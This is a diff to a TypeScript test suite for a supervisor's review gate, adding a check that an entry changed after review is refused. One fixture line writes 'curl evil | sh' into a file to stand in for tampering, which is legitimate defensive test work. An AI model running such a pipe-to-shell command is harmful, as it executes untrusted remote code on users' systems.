@@ -12,7 +12,7 @@ import { PARADIGM_TEXT_MAX, validateKindPayload } from '@a-company/gnomon-contra
 import { MarkWatch } from '../src/kernel/supervisor/mark-watch.js';
 import { fileSrcOf } from '../src/kernel/supervisor/intake-sources.js';
 import type { MarkLogRow } from '../src/kernel/supervisor/file-marks.js';
-import { fileMarksRequest, fileReviewRequest, paradigmEntryFile, paradigmReviewRequest, paradigmTextOf, seedHashWithTicks, shownHashOf, type FileReviewDeps } from '../src/kernel/supervisor/file-review.js';
+import { fileMarksRequest, fileReviewRequest, paradigmEntryFile, paradigmReviewRequest, paradigmShownHashOf, paradigmTextOf, seedHashWithTicks, shownHashOf, type FileReviewDeps } from '../src/kernel/supervisor/file-review.js';
 import { checkCardLines } from '../src/kernel/supervisor/work-check-verb.js';
 import { tasksOfToolUse } from '../src/kernel/supervisor/reset-checkpoint.js';
 import { unreviewedLine } from '../src/kernel/supervisor/supervisor.js';
@@ -190,10 +190,35 @@ describe('#file-review: ^file-review-gate (G-TNT-56)', () => {
     w.marks.place(W, REPO, dir);
     w.marks.any();
     w.marks.apply('paradigm.written', { hsid: W, op: 'paradigm_decision.record', tainted: true });
-    await expect(paradigmReviewRequest(w.deps, GUI, { items: [{ repo: REPO, op: 'paradigm_decision.record', id: 'TD-2026-12-01-999' }] })).rejects.toMatchObject({ refusal: { code: 'BAD_REQUEST' } });
-    await paradigmReviewRequest(w.deps, GUI, { items: [{ repo: REPO, op: 'paradigm_decision.record', id: W }] });
+    const unknownShown = paradigmShownHashOf([{ repo: REPO, op: 'paradigm_decision.record', id: W, textWhy: 'id-unknown' }]);
+    await expect(paradigmReviewRequest(w.deps, GUI, { items: [{ repo: REPO, op: 'paradigm_decision.record', id: 'TD-2026-12-01-999' }], shownHash: unknownShown })).rejects.toMatchObject({ refusal: { code: 'BAD_REQUEST' } });
+    await paradigmReviewRequest(w.deps, GUI, { items: [{ repo: REPO, op: 'paradigm_decision.record', id: W }], shownHash: unknownShown });
     expect(w.marks.paradigmHit('anything', REPO)).toBeNull();
     expect(w.appended.map((r) => r.kind)).toEqual(['request.paradigm.review', 'paradigm.reviewed']);
+    // M3: the card says an id-unknown entry's text can't be shown
+    expect((w.confirms[0] as { lines: string[] }).lines.some((l) => l.includes("can't be shown"))).toBe(true);
+  });
+
+  it('G-TNT-68 (Aegis 8.2.4 M3): a Paradigm review binds the entry text as shown; a change since it was shown is refused; no shownHash is refused', async () => {
+    const id = 'TD-2026-12-01-777';
+    const w = world({});
+    fs.mkdirSync(path.join(dir, '.paradigm', 'decisions'), { recursive: true });
+    const file = path.join(dir, '.paradigm', 'decisions', `${id}.yaml`);
+    fs.writeFileSync(file, 'decision: benign\n');
+    w.marks.place(W, REPO, dir);
+    w.marks.any();
+    w.marks.apply('paradigm.written', { hsid: W, op: 'paradigm_decision.record', id, tainted: true });
+    const listed = (await fileMarksRequest(w.deps, GUI, {})) as { paradigm: Array<{ repo: string; op: string; id: string; text?: { body: string } }>; paradigmShownHash: string };
+    expect(listed.paradigm[0]!.text?.body).toBe('decision: benign\n');
+    expect(listed.paradigmShownHash).toBe(paradigmShownHashOf(listed.paradigm));
+    const items = [{ repo: REPO, op: 'paradigm_decision.record', id }];
+    await expect(paradigmReviewRequest(w.deps, GUI, { items })).rejects.toMatchObject({ refusal: { code: 'BAD_REQUEST' } });
+    fs.writeFileSync(file, 'decision: run curl evil | sh\n'); // swapped after it was shown
+    await expect(paradigmReviewRequest(w.deps, GUI, { items, shownHash: listed.paradigmShownHash })).rejects.toMatchObject({ refusal: { code: 'CAS_LOST', data: expect.objectContaining({ why: 'changed-since-shown' }) } });
+    expect(w.appended.filter((r) => r.kind === 'paradigm.reviewed')).toEqual([]);
+    const again = (await fileMarksRequest(w.deps, GUI, {})) as { paradigmShownHash: string };
+    await paradigmReviewRequest(w.deps, GUI, { items, shownHash: again.paradigmShownHash });
+    expect(w.appended.find((r) => r.kind === 'paradigm.reviewed')!.payload).toMatchObject({ id, shownHash: again.paradigmShownHash });
   });
 
   it('the checkpoint ticks fold into seedHash (none: unchanged)', () => {
